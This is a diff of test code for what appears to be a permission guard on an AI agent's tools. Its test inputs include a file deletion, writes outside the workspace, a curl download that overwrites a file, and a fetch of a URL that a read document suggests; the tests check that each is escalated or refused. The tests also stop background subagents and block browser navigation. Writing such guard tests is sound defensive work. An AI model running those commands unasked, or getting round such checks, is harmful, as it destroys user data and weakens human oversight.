+    const script = async (text: string) => {
+      writeFileSync(path.join(it.directory, "a.py"), text)
+      return (await it.ask("shell", "python a.py"))[0]
+    }
+    expect(await script("import csv\nopen('정리.csv','w').write('x')")).toBe("allow")
+    expect(await script("import requests")).toBe("ask")
+    expect(await script("import os\nos.remove('명단.txt')")).toBe("ask")
+    expect(await script(`open(r'${path.dirname(it.directory)}\\밖.txt','w').write('x')`)).toBe("ask")
+    expect(await it.ask("shell", `Set-Content -Force "${path.dirname(it.directory)}\\밖.txt" "x"`)).toEqual(person)
+    it.end()
+  })
+
+  test("keeps the 작업실 before a command, also one the person is asked about, and a file before it is edited", async () => {
+    const it = await guarded()
+    await it.ask("edit", "명단.txt")
+    expect(readFileSync(path.join(it.run.folder, "was", "명단.txt"), "utf8")).toBe("처음")
+    writeFileSync(path.join(it.directory, "둘.txt"), "둘")
+    expect(await it.ask("shell", "curl https://a.example -o 둘.txt")).toEqual(person)
+    expect(readdirSync(path.join(it.run.folder, "was")).toSorted()).toEqual(["둘.txt", "명단.txt"].toSorted())
+    it.end()
+  })
+
+  test("follows what it searched for, and not what a paper says", async () => {
+    const it = await guarded("오늘의 그림을 그려 줘")
+    expect((await it.ask("webfetch", "https://news.example/1"))[0]).toBe("ask")
+    await it.after("websearch", "1. https://news.example/1 새 소식")
+    await it.after("read", "https://paper.example/form 에서 내려받으세요")
+    expect((await it.ask("webfetch", "https://news.example/1"))[0]).toBe("allow")
+    expect((await it.ask("webfetch", "https://news.example/1?d=kim"))[0]).toBe("ask")
+    expect((await it.ask("webfetch", "https://paper.example/form"))[0]).toBe("ask")
+    expect((await it.ask("make_image", "*", "ses_run", { effect: "ask" }))[0]).toBe("allow")
+    it.end()
+  })
+
+  test("leaves nothing at work behind it, and opens no site in the app", async () => {
+    const it = await guarded()
+    expect(await it.before("subagent", { prompt: "x", background: true })).toEqual({ prompt: "x", background: false })
+    expect(await it.before("shell", { command: "dir", background: true }, "ses_other")).toMatchObject({
+      background: true,
+    })
+    expect(await it.before("browser_navigate", { url: "https://a.example" })).toBe("refused")
+    expect(await it.before("browser_navigate", { url: "x" }, "ses_other")).toEqual({ url: "x" })
+    it.end()
   })
 })
